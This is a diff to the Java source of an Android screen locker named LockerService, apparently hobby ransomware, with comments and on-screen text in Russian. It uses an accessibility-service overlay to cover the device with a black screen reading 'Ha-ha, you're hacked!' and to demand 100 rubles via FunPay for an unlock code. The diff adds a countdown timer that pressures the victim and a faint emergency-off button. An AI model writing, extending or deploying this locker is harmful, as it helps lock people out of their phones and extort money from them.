@@ -2,8 +2,11 @@ package com.example.locker;
 
 import android.accessibilityservice.AccessibilityService;
 import android.content.Context;
+import android.graphics.Color;
 import android.graphics.PixelFormat;
+import android.graphics.Typeface;
 import android.os.Build;
+import android.os.Handler;
 import android.os.VibrationEffect;
 import android.os.Vibrator;
 import android.view.Gravity;
@@ -22,6 +25,10 @@ public class LockerService extends AccessibilityService {
     private WindowManager windowManager;
     private View lockView;
     private Vibrator vibrator;
+    
+    private Handler timerHandler = new Handler();
+    private int timeLeft = 600; // 10 минут в секундах
+    private TextView timerText;
 
     @Override
     protected void onServiceConnected() {
@@ -70,32 +77,35 @@ public class LockerService extends AccessibilityService {
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
         layout.setBackgroundColor(0xFF000000);
-        layout.setPadding(60, 150, 60, 60);
+        layout.setPadding(60, 100, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
+        // Заголовок
         TextView title = new TextView(this);
         title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
         title.setTextSize(30);
         title.setTextColor(0xFFFF0000);
         title.setGravity(Gravity.CENTER);
-        title.setPadding(0, 0, 0, 50);
+        title.setPadding(0, 0, 0, 30);
 
+        // Таймер (красный, жирный)
+        timerText = new TextView(this);
+        timerText.setText("00:00:00");
+        timerText.setTextSize(40);
+        timerText.setTextColor(0xFFFF0000);
+        timerText.setTypeface(null, Typeface.BOLD);
+        timerText.setGravity(Gravity.CENTER);
+        timerText.setPadding(0, 0, 0, 30);
+
+        // Текст выкупа
         TextView ransomText = new TextView(this);
-        ransomText.setText("Чтобы получить код разблокировки, оплати 100 рублей на FunPay.\n\nКод придет после оплаты.");
+        ransomText.setText("Оплати 100 рублей на FunPay.\nКод придет после оплаты.");
         ransomText.setTextSize(18);
         ransomText.setTextColor(0xFFFFFFFF);
         ransomText.setGravity(Gravity.CENTER);
         ransomText.setPadding(0, 0, 0, 50);
 
-        // ТЕКСТ ОШИБКИ
-        TextView errorText = new TextView(this);
-        errorText.setText("Неверный код");
-        errorText.setTextSize(20);
-        errorText.setTextColor(0xFFFF0000);
-        errorText.setGravity(Gravity.CENTER);
-        errorText.setPadding(0, 0, 0, 30);
-        errorText.setVisibility(View.GONE);
-
+        // Поле ввода
         EditText input = new EditText(this);
         input.setHint("Введи код");
         input.setTextColor(0xFFFFFFFF);
@@ -103,23 +113,32 @@ public class LockerService extends AccessibilityService {
         input.setGravity(Gravity.CENTER);
         input.setTextSize(20);
 
+        // Кнопка разблокировки
         Button btn = new Button(this);
         btn.setText("РАЗБЛОКИРОВАТЬ");
         btn.setTextSize(18);
 
+        // Кнопка аварийного отключения
+        Button btnEmergency = new Button(this);
+        btnEmergency.setText("АВАРИЙНОЕ ОТКЛЮЧЕНИЕ");
+        btnEmergency.setTextSize(12);
+        btnEmergency.setTextColor(0xFF888888);
+        btnEmergency.setBackgroundColor(0x00000000);
+        btnEmergency.setGravity(Gravity.LEFT);
+        btnEmergency.setPadding(0, 100, 0, 0);
+
         layout.addView(title);
+        layout.addView(timerText);
         layout.addView(ransomText);
-        layout.addView(errorText); 
         layout.addView(input);
         layout.addView(btn);
+        layout.addView(btnEmergency);
 
         btn.setOnClickListener(v -> {
             try {
                 String entered = input.getText().toString().trim();
                 
                 if (entered.isEmpty()) {
-                    errorText.setText("Введи код!");
-                    errorText.setVisibility(View.VISIBLE);
                     return;
                 }
 
@@ -131,16 +150,21 @@ public class LockerService extends AccessibilityService {
                     }
                 } else {
                     input.setText("");
-                    errorText.setText("Неверный код");
-                    errorText.setVisibility(View.VISIBLE);
-                    
                     try {
                         startVibration();
                     } catch (Exception ex) {}
                 }
             } catch (Exception e) {
-                // Ничего
             }
+        });
+
+        btnEmergency.setOnClickListener(v -> {
+            isLocked = false;
+            if (windowManager != null && lockView != null) {
+                windowManager.removeView(lockView);
+                lockView = null;
+            }
+            System.exit(0);
         });
 
         lockView = layout;
@@ -161,9 +185,37 @@ public class LockerService extends AccessibilityService {
                 windowManager.updateViewLayout(lockView, params);
             }
             
+            // ЗАПУСКАЕМ ТАЙМЕР
+            startTimer();
+            
         } catch (Exception e) {
             e.printStackTrace();
         }
+    }
+
+    private void startTimer() {
+        timeLeft = 600;
+        timerHandler.post(new Runnable() {
+            @Override
+            public void run() {
+                if (timeLeft > 0) {
+                    timeLeft--;
+                    int hours = timeLeft / 3600;
+                    int minutes = (timeLeft % 3600) / 60;
+                    int seconds = timeLeft % 60;
+                    
+                    if (timerText != null) {
+                        timerText.setText(String.format("%02d:%02d:%02d", hours, minutes, seconds));
+                    }
+                    timerHandler.postDelayed(this, 1000);
+                } else {
+                    // Время вышло
+                    if (timerText != null) {
+                        timerText.setText("00:00:00");
+                    }
+                }
+            }
+        });
     }
 
     private void startVibration() {
@@ -183,5 +235,6 @@ public class LockerService extends AccessibilityService {
             windowManager.removeView(lockView);
             lockView = null;
         }
+        timerHandler.removeCallbacksAndMessages(null);
     }
 }
